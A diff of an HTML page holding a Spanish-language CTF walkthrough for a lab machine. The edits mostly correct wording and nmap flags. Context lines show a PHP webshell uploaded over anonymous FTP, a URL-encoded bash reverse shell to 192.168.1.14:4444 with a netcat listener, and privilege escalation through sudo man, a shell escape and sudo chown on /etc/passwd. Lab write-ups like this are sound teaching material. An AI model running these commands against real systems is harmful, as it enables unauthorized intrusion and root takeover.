@@ -39,7 +39,7 @@
         <p class="text-gray-300 leading-relaxed">
             Enumeración inicial con FTP anónimo y servidor web, explotación mediante subida de webshell y ejecución remota de comandos, 
             escalada de privilegios en cadena a través de usuarios (www-data → pingu → gladys) 
-            y abuso de sudo chown para modificar /etc/passwd, logrando finalmente acceso root. <code>root</code>.
+            y abuso de sudo chown para modificar /etc/passwd, logrando finalmente acceso como <code>root</code>.
         </p>
         </section>
 
@@ -47,7 +47,7 @@
         <section class="mb-10">
         <h2 class="text-2xl font-semibold mb-2">🔍 Reconocimiento</h2>
         <pre><code class="language-bash">
-            sudo nmap -p- -open -O -sS -sCV -min-rate 5000 -n -Pn 172.17.0.2
+            sudo nmap -p- --open -O -sS -sCV --min-rate 5000 -n -Pn 172.17.0.2
 
             PORT   STATE SERVICE VERSION
             21/tcp open  ftp     vsftpd 3.0.5
@@ -101,7 +101,7 @@
         </section>
 
         <section class="mb-10">
-            <p class="text-gray-300">entramos a ftp con <code>ftp 172.17.0.2</code> como usuario Anonymous</p>
+            <p class="text-gray-300">Entramos por FTP con <code>ftp 172.17.0.2</code> como usuario anonymous</p>
             
             <pre><code class="language-bash">
                 #es <?php "contenido" ?>
@@ -112,28 +112,28 @@
                 ftp> put shell.php
             </code></pre>
 
-            <p class="text-gray-300">Y nos dirigimos hacia los subido:</p>
+            <p class="text-gray-300">Y nos dirigimos a lo que subimos:</p>
 
             <img src="../Assets/anonymouspingu/1-lfi.png" class="mt-4 mb-4 rounded-lg shadow-lg" alt="inicio">
 
             
-            <p class="text-gray-300">Ahora creamos una reser shell</p>
+            <p class="text-gray-300">Ahora creamos una reverse shell</p>
             
 
             <p class="text-gray-300">
-                nos ponemos a la escucha del puerto
+                Nos ponemos a la escucha en el puerto
             </p>
             <pre><code class="language-bash">
             nc -lvnp 4444
             </code></pre>
 
-            <p class="text-gray-300">y en el directorio lanzamos la shell:
+            <p class="text-gray-300">Y en el directorio lanzamos la shell:
             </p>
             <pre><code class="language-bash">
 http://172.17.0.2/upload/shell.php?cmd=/bin/bash+-c+'bash+-i+>%26+/dev/tcp/192.168.1.14/4444+0>%261'
             </code></pre>
             <p class="text-gray-300">
-                Con esto entramos al ssh con el usuario www-data
+                Con esto obtenemos acceso como el usuario www-data
             </p>
         </section>
 
@@ -141,7 +141,7 @@ http://172.17.0.2/upload/shell.php?cmd=/bin/bash+-c+'bash+-i+>%26+/dev/tcp/192.1
         <section class="mb-10">
         <h2 class="text-2xl font-semibold mb-2">👑 Escalada a root</h2>
         <p class="text-gray-300">Si hacemos sudo -l vemos que podemos ejecutar man como el usuario pingu. 
-            Podemos abusar de este para migrar a ese user.</p>
+            Podemos abusar de esto para migrar a ese usuario.</p>
 
         <pre><code class="language-bash">
         sudo -l
@@ -155,7 +155,7 @@ http://172.17.0.2/upload/shell.php?cmd=/bin/bash+-c+'bash+-i+>%26+/dev/tcp/192.1
         </code></pre>
 
         <p class="text-gray-300">
-            Hacemos otra vez un <code>sudo -l</code> .
+            Hacemos otra vez un <code>sudo -l</code>.
         </p>
 
         <pre><code class="language-bash">
@@ -174,7 +174,7 @@ http://172.17.0.2/upload/shell.php?cmd=/bin/bash+-c+'bash+-i+>%26+/dev/tcp/192.1
         !/bin/bash
         </code></pre>
         <p class="text-gray-300">
-            Migramos al user gladys. Hacemos otra vez <code>sudo -l</code>:
+            Migramos al usuario gladys. Hacemos otra vez <code>sudo -l</code>:
         </p>
         <pre><code class="language-bash">
         sudo -l
